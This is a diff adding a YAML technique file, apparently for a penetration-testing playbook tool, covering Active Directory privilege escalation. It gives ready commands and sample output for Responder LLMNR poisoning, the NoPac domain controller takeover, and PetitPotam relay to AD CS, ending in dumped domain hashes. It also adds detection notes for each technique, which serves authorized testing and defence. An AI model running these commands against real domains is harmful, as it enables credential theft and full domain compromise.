@@ -1,0 +1,78 @@
+id: ad-domain-trusts-nopac
+title: Advanced Active Directory (NoPac, PetitPotam, Trusts)
+category: ad
+description: 'Methodology for critical domain privilege escalation: NoPac sAMAccountName Spoofing (CVE-2021-42278/42287), PetitPotam AD CS Certificate Relay, Responder LLMNR Poisoning, and Cross-Forest Domain Trusts.'
+triggers:
+  ports:
+    - 88
+    - 389
+    - 445
+tags:
+  - active-directory
+  - nopac
+  - petitpotam
+  - adcs
+  - trusts
+  - responder
+techniques:
+  - id: ad-responder-llmnr
+    title: LLMNR / NBT-NS Poisoning (Responder)
+    phase: reconnaissance
+    purpose: Poison broadcast LLMNR/NBT-NS queries on the local subnet to capture NetNTLMv2 hashes or relay authentication.
+    commands:
+      - cmd: sudo responder -I tun0 -dwv -F
+    expectedOutput:
+      - '[+] [LLMNR]  Poisoned answer sent to 10.10.10.50 for name WIN-SRV'
+      - '[+] [SMB] NTLMv2-SSP Client: 10.10.10.50'
+      - '[+] [SMB] Hash: jdoe::CORP:8a3f...'
+    commonMistakes:
+      - Turn off `SMB = Off` and `HTTP = Off` in `/etc/responder/Responder.conf` if using ntlmrelayx instead.
+    why: When DNS fails, Windows falls back to LLMNR/NBT-NS broadcasts; answering them makes victims authenticate to you, yielding NetNTLMv2 hashes to crack or relay.
+    detection: Rogue LLMNR/NBT-NS responses on the subnet; defenders plant honey-names and alert on any answer (LLMNR should be off).
+    references:
+      - https://wadcoms.github.io/
+    tags:
+      - ad
+      - poisoning
+      - relay
+      - netntlm
+  - id: ad-nopac-exploit
+    title: NoPac Domain Controller Takeover (CVE-2021-42278 / 42287)
+    phase: privesc
+    purpose: Exploit sAMAccountName spoofing to obtain a Kerberos Service Ticket for the Domain Controller as DA without admin credentials.
+    commands:
+      - cmd: python3 noPac.py "{{DOMAIN|corp.local}}/{{USERNAME}}:{{PASSWORD}}" -dc-ip {{TARGET}} --impersonate Administrator -use-ldap -dump-ws
+    expectedOutput:
+      - '[*] Domain Controller: DC.corp.local'
+      - '[*] Impersonating Administrator...'
+      - '[+] Dumping DC hashes: Administrator:500:aad3b4...:31d6cfe0...:::'
+    commonMistakes:
+      - Standard user must have permission to create a machine account (`MachineAccountQuota` > 0).
+    why: CVE-2021-42278/42287 abuse sAMAccountName spoofing so a renamed machine account yields a TGS as the DC, escalating from any domain user to DA without admin rights (unpatched DCs).
+    detection: Machine account sAMAccountName changes (4781/4662) and TGS requests resolving to the DC name — the patched KDC rejects the mismatch.
+    references:
+      - https://wadcoms.github.io/
+    tags:
+      - ad
+      - cve
+      - privesc
+  - id: ad-petitpotam-adcs
+    title: PetitPotam MS-EFSRPC & AD CS NTLM Relay
+    phase: privesc
+    purpose: Coerce Domain Controller authentication over MS-EFSRPC and relay it to AD CS Web Enrollment to obtain a machine certificate for the DC.
+    commands:
+      - cmd: impacket-ntlmrelayx -t "http://{{CA_SERVER|ca.corp.local}}/certsrv/certfnsh.asp" -smb2support --template DomainController & python3 PetitPotam.py {{LHOST|10.10.14.2}} {{TARGET}}
+    expectedOutput:
+      - '[*] Requesting certificate for DC$ from CA...'
+      - '[*] Got certificate (base64): MIIE...'
+    commonMistakes:
+      - Request TGT with `gettgtpkinit.py` using the base64 certificate to get DC Kerberos ticket.
+    why: MS-EFSRPC coercion forces the DC to authenticate to you; relaying that NTLM to AD CS Web Enrollment issues a DC certificate, which PKINIT turns into the DC’s TGT (ESC8).
+    detection: Unexpected EFSRPC calls to a DC and NTLM relay to the CA HTTP enrollment endpoint; a DC-account cert request from an odd host is the giveaway.
+    references:
+      - https://wadcoms.github.io/
+    tags:
+      - ad
+      - coercion
+      - ntlm-relay
+      - adcs
